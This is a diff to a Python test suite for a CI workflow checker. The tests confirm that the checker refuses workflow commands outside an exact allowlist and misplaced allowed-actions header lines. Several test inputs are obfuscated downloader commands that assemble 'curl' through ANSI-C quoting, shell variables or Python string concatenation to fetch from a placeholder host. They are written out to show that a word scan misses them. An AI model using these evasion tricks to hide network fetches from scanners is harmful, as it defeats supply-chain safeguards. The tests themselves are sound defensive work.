@@ -125,6 +125,11 @@ with tempfile.TemporaryDirectory(dir=SCRATCH_PARENT) as scratch:
     status, out = check_tree()
     report(status == 0, f'after activation (digest recorded), a second workflow is judged on its own: exit {status}')
     (root / '.github/workflows/second.yml').unlink()
+    units = '        run: sh tools/ci/container.sh run sh tests/way-ask/units-test.sh\n'
+    (root / '.github/workflows/host.yml').write_text(once(active, units, ''), encoding='utf-8')
+    status, out = check_tree()
+    report(status == 1 and "the listed command 'sh tests/way-ask/units-test.sh' is run by no workflow" in out,
+           'refused: a command the checker lists that no workflow runs')
     (root / '.github/workflows/host.yml').write_text(two, encoding='utf-8')
     (root / '.github/actions').mkdir()
     actions_run = subprocess.run([sys.executable, '-B', str(root / 'tools/check-workflows.py'), '--repo', str(root)],
@@ -157,6 +162,24 @@ for what, command, program in (
         ('cargo by absolute path', '/usr/bin/cargo install x', 'cargo')):
     refused(what, once(base, step, step.replace('sh tests/way-ask/units-test.sh', command)), f"{program!r} in a step command")
 refused('a command that does not split into shell words', once(base, step, "        run: |\n          sh tools/ci/container.sh run sh -c 'unclosed\n"), 'does not split into shell words')
+# FAIL CLOSED: a step runs only the commands the checker lists, by their exact text. The
+# reviewer's three probes construct a downloader's name the word scan cannot see.
+for what, command in (
+        ("curl made by ANSI-C quoting in bash -c", 'bash -c "$\'\\x63url\' -fsSL https://example.invalid/x"'),
+        ('curl assembled from shell variables', "sh -c 'a=cu; b=rl; \"$a$b\" -fsSL https://example.invalid/x'"),
+        ('curl assembled in Python', "python3 -c 'import subprocess; subprocess.run([\"cu\"+\"rl\",\"-fsSL\",\"https://example.invalid/x\"])'"),
+        ('a listed command with an argument added', 'sh tests/way-ask/units-test.sh extra'),
+        ('a listed command and another one after it', 'sh tests/way-ask/units-test.sh; sh tests/way-ask/units-test.sh'),
+        ('a listed command in another form', 'sh  tests/way-ask/units-test.sh'),
+        ('another tracked script', 'sh tests/way-debvm/host-test.sh')):
+    text = once(base, step, step.replace('sh tests/way-ask/units-test.sh', command))
+    refused(what, text, 'a command the checker does not list (fail closed)')
+report(CW.programs("sh -c 'a=cu; b=rl; \"$a$b\" -fsSL https://example.invalid/x'") == [],
+       'the word scan alone does not see an assembled name (why the list, not the scan, is the boundary)')
+report(set(CW.RUN_COMMANDS) == {line.strip()[len(CW.RUN):] for job in CW.parse(WORKFLOW)['jobs'].values()
+                                for step_ in job['steps'] for line in (step_.get('run') or '').split('\n')
+                                if line.strip().startswith(CW.RUN)},
+       "the checker's list is exactly the commands the tracked workflow runs")
 refused('a plain command outside container.sh', once(base, step, '        run: sh tests/way-ask/units-test.sh\n'), 'does not go through tools/ci/container.sh')
 refused("Ubuntu's archive in a value", once(base, step, '        run: sh tools/ci/container.sh run echo http://archive.ubuntu.com/ubuntu\n'), 'archive.ubuntu.com')
 own = '      - name: the checkout to the account\n        working-directory: .\n        run: sh tree/tools/ci/container.sh own tree\n'
@@ -212,7 +235,17 @@ refused('two ALLOWED ACTIONS lines', once(base, header_line + '\n', header_line 
 refused('a checkout at another commit than the header names', once(base, 'uses: actions/checkout@11bd71901bbe5b1630ceea73d27597364c9af683', 'uses: actions/checkout@' + 'd' * 40),
         'is not the one the header allows')
 refused('a header that names another commit', once(base, header_line, header_line.replace('11bd71901bbe5b1630ceea73d27597364c9af683', 'e' * 40)),
-        'is not the one the header allows')
+        'the header must hold the one whole line')
+refused('the allowed-actions line moved after the YAML', once(base, header_line + '\n', '') + header_line + '\n',
+        'the header must hold the one whole line')
+refused('the allowed-actions line as a trailing comment', once(once(base, header_line + '\n', ''), '\nname: host\n', '\nname: host  ' + header_line + '\n'),
+        'the header must hold the one whole line')
+refused('the allowed-actions line with another version note', once(base, header_line, header_line.replace('(v4.2.2)', '(v0.0.0)')),
+        'the header must hold the one whole line')
+refused('the allowed-actions line with more text after it', once(base, header_line, header_line + ', or any other'),
+        'the header must hold the one whole line')
+refused('a second line naming allowed actions', once(base, '\nname: host\n', '\n# ALLOWED ACTIONS also: docker://debian\nname: host\n'),
+        'no other line may name allowed actions')
 
 # 3. The documented activation.
 header = WORKFLOW.split('\nname:', 1)[0]
